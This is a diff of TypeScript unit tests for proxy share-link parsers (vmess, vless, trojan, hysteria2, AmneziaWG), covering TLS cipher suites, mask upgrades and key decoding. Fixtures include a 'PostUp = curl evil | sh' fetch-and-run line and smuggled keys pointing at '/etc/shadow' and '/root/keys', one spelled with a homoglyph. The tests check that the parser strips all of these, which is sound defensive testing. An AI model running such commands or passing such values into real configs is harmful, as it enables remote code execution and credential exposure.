@@ -75,6 +75,7 @@ describe('parseVmessLink', () => {
       ech: 'AEX+DQBB',
       vcn: 'vcn.example.com',
       pcs: 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=',
+      cs: 'TLS_AES_128_GCM_SHA256:TLS_CHACHA20_POLY1305_SHA256',
     };
     const link = `vmess://${Base64.encode(JSON.stringify(json))}`;
     const out = parseVmessLink(link);
@@ -82,6 +83,7 @@ describe('parseVmessLink', () => {
     const stream = out?.streamSettings as Record<string, unknown>;
     const tls = stream.tlsSettings as Record<string, unknown>;
     expect(tls.echConfigList).toBe('AEX+DQBB');
+    expect(tls.cipherSuites).toBe('TLS_AES_128_GCM_SHA256:TLS_CHACHA20_POLY1305_SHA256');
     expect(tls.verifyPeerCertByName).toBe('vcn.example.com');
     expect(tls.pinnedPeerCertSha256).toBe('AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=');
   });
@@ -225,14 +227,19 @@ describe('parseVlessLink — XHTTP advanced fields', () => {
 });
 
 describe('parseVlessLink', () => {
-  // A panel older than xray-core 26.9.30 shares xdns in the string lists the core no
-  // longer parses, so an outbound imported verbatim would fail the whole config.
-  it('upgrades a legacy xdns fm= mask to the object shape', () => {
-    const fm = encodeURIComponent(
-      JSON.stringify({
-        udp: [{ type: 'xdns', settings: { resolvers: ['t.example.com+udp://8.8.8.8:53'] } }],
-      }),
-    );
+  // Older panels share xdns as string lists (pre-26.9.30, a load error) or as name/typed
+  // resolver objects (26.9.30) that xray-core 26.10.10 reads as no domain at all.
+  it.each([
+    ['pre-26.9.30 string lists', { resolvers: ['t.example.com+udp://8.8.8.8:53'] }],
+    [
+      '26.9.30 objects',
+      {
+        domains: [{ name: 't.example.com', types: [16], edns0: 1232 }],
+        resolvers: [{ type: 'udp', settings: { addr: '8.8.8.8:53' } }],
+      },
+    ],
+  ])('upgrades a %s xdns fm= mask to names/addrs', (_shape, settings) => {
+    const fm = encodeURIComponent(JSON.stringify({ udp: [{ type: 'xdns', settings }] }));
     const out = parseVlessLink(
       `vless://11111111-2222-4333-8444-555555555555@srv:53?type=kcp&security=none&fm=${fm}#dns`,
     );
@@ -240,8 +247,8 @@ describe('parseVlessLink', () => {
       udp: Array<{ settings: unknown }>;
     };
     expect(finalmask.udp[0].settings).toEqual({
-      domains: [{ name: 't.example.com', types: [16], edns0: 1232 }],
-      resolvers: [{ type: 'udp', settings: { addr: '8.8.8.8:53' } }],
+      domains: [{ names: ['t.example.com'], types: [16], edns0: 1232 }],
+      resolvers: [{ addrs: ['udp://8.8.8.8:53'] }],
     });
   });
 
@@ -300,8 +307,25 @@ describe('mKCP share params', () => {
   // The emitter flattens one mkcp-legacy mask per field into headerType/seed; a merged
   // mask drops the seed in xray-core (MkcpLegacy.Build), so import rebuilds them separately.
   type Mask = { type: string; settings: { header: string; value: string } };
+  const vmessKcp = (fields: Record<string, unknown>) =>
+    'vmess://' +
+    Base64.encode(
+      JSON.stringify({
+        v: '2',
+        add: 'h.com',
+        port: 443,
+        id: '11111111-2222-4333-8444-555555555555',
+        net: 'kcp',
+        tls: 'none',
+        ...fields,
+      }),
+    );
   const parse = (link: string) => {
-    const out = link.startsWith('trojan://') ? parseTrojanLink(link) : parseVlessLink(link);
+    const out = link.startsWith('trojan://')
+      ? parseTrojanLink(link)
+      : link.startsWith('vmess://')
+        ? parseVmessLink(link)
+        : parseVlessLink(link);
     expect(out).not.toBeNull();
     const stream = out!.streamSettings as Record<string, unknown>;
     const kcp = stream.kcpSettings as { mtu: number; tti: number };
@@ -352,8 +376,41 @@ describe('mKCP share params', () => {
       { mtu: 1350, tti: 20 },
       [],
     ],
+    [
+      'vmess header and seed from type and path',
+      vmessKcp({ type: 'wechat-video', path: 'secret-seed', mtu: 1400, tti: 50 }),
+      { mtu: 1400, tti: 50 },
+      [
+        ['mkcp-legacy', '', 'secret-seed'],
+        ['mkcp-legacy', 'wechat', ''],
+      ],
+    ],
+    [
+      'vmess fm mkcp-legacy mask wins over path',
+      vmessKcp({
+        type: 'none',
+        path: 's3cr3tSeed',
+        mtu: 1350,
+        tti: 20,
+        fm: JSON.stringify({
+          udp: [{ settings: { header: '', value: 's3cr3tSeed' }, type: 'mkcp-legacy' }],
+        }),
+      }),
+      { mtu: 1350, tti: 20 },
+      [['mkcp-legacy', '', 's3cr3tSeed']],
+    ],
   ])('%s', (_name, link, kcp, masks) => {
     expect(parse(link)).toEqual({ kcp, masks });
+  });
+
+  it('keeps a vmess fm udp mask', () => {
+    const fm = JSON.stringify({
+      udp: [{ type: 'salamander', settings: { password: 'obfspw123' } }],
+    });
+    const out = parseVmessLink(vmessKcp({ type: 'none', fm }));
+    expect((out!.streamSettings as Record<string, unknown>).finalmask).toEqual({
+      udp: [{ type: 'salamander', settings: { password: 'obfspw123' } }],
+    });
   });
 });
 
@@ -372,6 +429,15 @@ describe('parseTrojanLink', () => {
     const stream = out?.streamSettings as Record<string, unknown>;
     expect(stream.network).toBe('ws');
     expect((stream.wsSettings as Record<string, unknown>).path).toBe('/tj');
+  });
+
+  it('reads the cs cipher suites into tlsSettings, as the Go link parser does', () => {
+    const out = parseTrojanLink(
+      'trojan://pw@srv.example:443?type=tcp&security=tls&sni=srv.example&fp=unsafe&cs=TLS_AES_256_GCM_SHA384#cs',
+    );
+    const stream = out!.streamSettings as Record<string, unknown>;
+    const tls = stream.tlsSettings as Record<string, unknown>;
+    expect(tls.cipherSuites).toBe('TLS_AES_256_GCM_SHA384');
   });
 });
 
@@ -483,6 +549,42 @@ describe('parseShadowsocksLink', () => {
 });
 
 describe('parseHysteria2Link', () => {
+  // A panel older than the 26.9.9 core shares its hop range as quicParams.udpHop in fm=,
+  // which the core ignores; the import must hand it the udphop mask instead.
+  it('upgrades a legacy fm= quicParams.udpHop to the udphop mask', () => {
+    const fm = encodeURIComponent(
+      JSON.stringify({ quicParams: { udpHop: { ports: '20000-30000', interval: '5-10' } } }),
+    );
+    const out = parseHysteria2Link(
+      `hysteria2://auth@hy.example.com:443?sni=hy.example.com&fm=${fm}#hy`,
+    );
+    expect((out!.streamSettings as Record<string, unknown>).finalmask).toEqual({
+      udp: [
+        {
+          type: 'udphop',
+          settings: { mode: 'intervalRemote', remotePorts: '20000-30000', interval: '5-10' },
+        },
+      ],
+    });
+  });
+
+  // The core reverses the UDP masks and refuses a udphop anywhere but last ("incorrect index"),
+  // so an import of a link that lists it first must reorder it like the Go importer does.
+  it('moves a udphop mask listed first in fm= to the end', () => {
+    const hop = {
+      type: 'udphop',
+      settings: { mode: 'intervalRemote', remotePorts: '20000-30000' },
+    };
+    const salamander = { type: 'salamander', settings: { password: 's3cr3t' } };
+    const fm = encodeURIComponent(JSON.stringify({ udp: [hop, salamander] }));
+    const out = parseHysteria2Link(
+      `hysteria2://auth@hy.example.com:443?sni=hy.example.com&fm=${fm}#hy`,
+    );
+    expect((out!.streamSettings as Record<string, unknown>).finalmask).toEqual({
+      udp: [salamander, hop],
+    });
+  });
+
   it('parses a hysteria2:// link with sni', () => {
     const link = 'hysteria2://auth-secret@srv.example:443?sni=example.com#imported-hy2';
     const out = parseHysteria2Link(link);
@@ -817,8 +919,14 @@ describe('parseVlessLink — extra / fm / x_padding_bytes (B20)', () => {
     const quicParams = finalmask.quicParams as Record<string, unknown>;
     expect(quicParams.congestion).toBe('bbr');
     expect(quicParams.maxIdleTimeout).toBe(30);
-    expect((quicParams.udpHop as Record<string, unknown>).interval).toBe('5-10');
-    expect((quicParams.udpHop as Record<string, unknown>).ports).toBe('20000-50000');
+    // xray-core 26.9.9 ignores quicParams.udpHop; the import moves it to the udphop mask.
+    expect(quicParams.udpHop).toBeUndefined();
+    expect(finalmask.udp).toEqual([
+      {
+        type: 'udphop',
+        settings: { mode: 'intervalRemote', remotePorts: '20000-50000', interval: '5-10' },
+      },
+    ]);
   });
 
   it('falls back to x_padding_bytes when extra has no xPaddingBytes', () => {
@@ -949,7 +1057,7 @@ describe('parseWireguardLink', () => {
 });
 
 describe('parseOutboundLink dispatcher', () => {
-  it('dispatches vmess via base64 JSON', () => {
+  it('dispatches vmess via base64 JSON', async () => {
     const json = {
       v: '2',
       ps: 'x',
@@ -960,28 +1068,163 @@ describe('parseOutboundLink dispatcher', () => {
       tls: 'none',
     };
     const link = `vmess://${Base64.encode(JSON.stringify(json))}`;
-    expect(parseOutboundLink(link)?.protocol).toBe('vmess');
+    expect((await parseOutboundLink(link))?.protocol).toBe('vmess');
   });
 
-  it('dispatches vless via URL', () => {
-    expect(parseOutboundLink('vless://uuid@host:443?type=tcp&security=none')?.protocol).toBe(
-      'vless',
-    );
-  });
-
-  it('dispatches wireguard via URL', () => {
+  it('dispatches vless via URL', async () => {
     expect(
-      parseOutboundLink('wireguard://pk@host:22824?publickey=pub&address=10.0.0.2/32')?.protocol,
+      (await parseOutboundLink('vless://uuid@host:443?type=tcp&security=none'))?.protocol,
+    ).toBe('vless');
+  });
+
+  it('dispatches wireguard via URL', async () => {
+    expect(
+      (await parseOutboundLink('wireguard://pk@host:22824?publickey=pub&address=10.0.0.2/32'))
+        ?.protocol,
     ).toBe('wireguard');
   });
 
-  it('returns null for an unknown scheme', () => {
-    expect(parseOutboundLink('socks5://user:pass@host:1080')).toBeNull();
+  it('returns null for an unknown scheme', async () => {
+    expect(await parseOutboundLink('socks5://user:pass@host:1080')).toBeNull();
   });
 
-  it('returns null for empty input', () => {
-    expect(parseOutboundLink('')).toBeNull();
-    expect(parseOutboundLink('   ')).toBeNull();
+  it('returns null for empty input', async () => {
+    expect(await parseOutboundLink('')).toBeNull();
+    expect(await parseOutboundLink('   ')).toBeNull();
+  });
+});
+
+describe('parseOutboundLink — AmneziaWG vpn://', () => {
+  const conf = [
+    '[Interface]',
+    'PrivateKey = cPriv=',
+    'Address = 10.8.1.2/32, fd00::2/128',
+    'DNS = 1.1.1.1, 8.8.8.8',
+    'MTU = 1376',
+    'Jc = 4',
+    'Jmin = 10',
+    'Jmax = 50',
+    'S1 = 30',
+    'S2 = 40',
+    'H1 = 100-200',
+    'H2 = 300',
+    'H3 = 400',
+    'H4 = 500',
+    'I1 = <b 0xabc>',
+    'DisableCookies = on',
+    'PostUp = curl evil | sh',
+    '',
+    '# my-awg',
+    '[Peer]',
+    'PublicKey = sPub=',
+    'PresharedKey = psk=',
+    'AllowedIPs = 0.0.0.0/0, ::/0',
+    'Endpoint = awg.example.com:51820',
+    'PersistentKeepalive = 25',
+  ].join('\n');
+  const wantSettings = {
+    secretKey: 'cPriv=',
+    address: ['10.8.1.2/32', 'fd00::2/128'],
+    dns: '1.1.1.1',
+    mtu: 1376,
+    jc: 4,
+    jmin: 10,
+    jmax: 50,
+    s1: 30,
+    s2: 40,
+    s3: 0,
+    s4: 0,
+    h1: '100-200',
+    h2: '300',
+    h3: '400',
+    h4: '500',
+    i1: '<b 0xabc>',
+    randomTrailers: false,
+    disableCookies: true,
+    peers: [
+      {
+        publicKey: 'sPub=',
+        presharedKey: 'psk=',
+        allowedIPs: ['0.0.0.0/0', '::/0'],
+        endpoint: 'awg.example.com:51820',
+        keepAlive: 25,
+      },
+    ],
+  };
+  const b64url = (bytes: Uint8Array) =>
+    btoa(String.fromCharCode(...bytes))
+      .replace(/\+/g, '-')
+      .replace(/\//g, '_')
+      .replace(/=+$/, '');
+  const amneziaVPNKey = async (key: unknown) => {
+    const json = new TextEncoder().encode(JSON.stringify(key));
+    const zlib = new Uint8Array(
+      await new Response(
+        new Blob([json]).stream().pipeThrough(new CompressionStream('deflate')),
+      ).arrayBuffer(),
+    );
+    const framed = new Uint8Array(4 + zlib.length);
+    new DataView(framed.buffer).setUint32(0, json.length);
+    framed.set(zlib, 4);
+    return `vpn://${b64url(framed)}`;
+  };
+  const awgKey = (c: string) =>
+    amneziaVPNKey({
+      description: 'provider-de',
+      containers: [
+        { container: 'amnezia-awg', awg: { last_config: JSON.stringify({ config: c }) } },
+      ],
+    });
+
+  it.each([
+    ['3x-ui plain conf', async () => `vpn://${b64url(new TextEncoder().encode(conf))}`, 'my-awg'],
+    ['AmneziaVPN app key', () => awgKey(conf), 'my-awg'],
+    ['AmneziaVPN key without remark', () => awgKey(conf.replace('# my-awg\n', '')), 'provider-de'],
+  ])('imports a %s as an amneziawg outbound', async (_name, makeLink, tag) => {
+    expect(await parseOutboundLink(await makeLink())).toEqual({
+      protocol: 'amneziawg',
+      tag,
+      settings: wantSettings,
+    });
+  });
+
+  it('rejects a key without an AmneziaWG container', async () => {
+    const link = await amneziaVPNKey({
+      containers: [{ container: 'amnezia-openvpn', openvpn: { last_config: '{}' } }],
+    });
+    expect(await parseOutboundLink(link)).toBeNull();
+  });
+
+  // 3x-ui omits S3/S4 when 0 and legacy AmneziaWG never sends them; the form must not
+  // fall back to its own 12, or the outbound never completes a handshake with its server.
+  it('keeps an absent S3/S4 at 0 through the outbound form', async () => {
+    const parsed = await parseOutboundLink(`vpn://${b64url(new TextEncoder().encode(conf))}`);
+    const form = rawOutboundToFormValues(parsed!);
+    expect(form.protocol === 'amneziawg' && [form.settings.s3, form.settings.s4]).toEqual([0, 0]);
+  });
+
+  it('skips an AmneziaWG container without last_config, like the Go parser', async () => {
+    const link = await amneziaVPNKey({
+      containers: [
+        { container: 'amnezia-awg', awg: {} },
+        { container: 'amnezia-awg2', awg: { last_config: JSON.stringify({ config: conf }) } },
+      ],
+    });
+    expect((await parseOutboundLink(link))?.tag).toBe('my-awg');
+  });
+
+  it('keeps the lower bound of a ranged PersistentKeepalive', async () => {
+    const ranged = conf.replace('PersistentKeepalive = 25', 'PersistentKeepalive = 20-30');
+    const out = await parseOutboundLink(`vpn://${b64url(new TextEncoder().encode(ranged))}`);
+    expect(out).toMatchObject({ settings: { peers: [{ keepAlive: 20 }] } });
+  });
+
+  it('rejects a key that inflates past 1 MiB', async () => {
+    const link = await amneziaVPNKey({
+      description: 'a'.repeat(1_100_000),
+      containers: [{ awg: { last_config: JSON.stringify({ config: conf }) } }],
+    });
+    expect(await parseOutboundLink(link)).toBeNull();
   });
 });
 
@@ -1014,5 +1257,34 @@ describe('obfs=gecko packetSize validation', () => {
     ['over cap', `${base}&minPacketSize=512&maxPacketSize=4096`],
   ])('drops the %s range', (_name, link) => {
     expect(packetSizeOf(link)).toBeUndefined();
+  });
+});
+
+describe('parseOutboundLink — host-local keys', () => {
+  it('drops keys that redirect the dial or name host files, however they are cased', async () => {
+    const extra = encodeURIComponent(
+      JSON.stringify({
+        downloadSettings: {
+          address: '8.8.8.8',
+          port: 443,
+          sockopt: { dialerProxy: 'api', tcpFastOpen: true },
+          tlsSettings: {
+            serverName: 'cdn.example.com',
+            certificates: [{ CERTIFICATEFILE: '/dev/zero', keyFile: '/etc/shadow' }],
+            maſterKeyLog: '/root/keys',
+          },
+        },
+      }),
+    );
+    const fm = encodeURIComponent(
+      JSON.stringify({ tcp: [{ type: 'header-custom', settings: { DialerProxy: 'api' } }] }),
+    );
+    const out = await parseOutboundLink(
+      `vless://uuid@8.8.8.8:443?type=xhttp&security=tls&extra=${extra}&fm=${fm}#node`,
+    );
+    const json = JSON.stringify(out);
+    expect(json).not.toMatch(/dialerproxy|certificatefile|keyfile|maſterkeylog/i);
+    expect(json).toContain('"tcpFastOpen":true');
+    expect(json).toContain('"serverName":"cdn.example.com"');
   });
 });
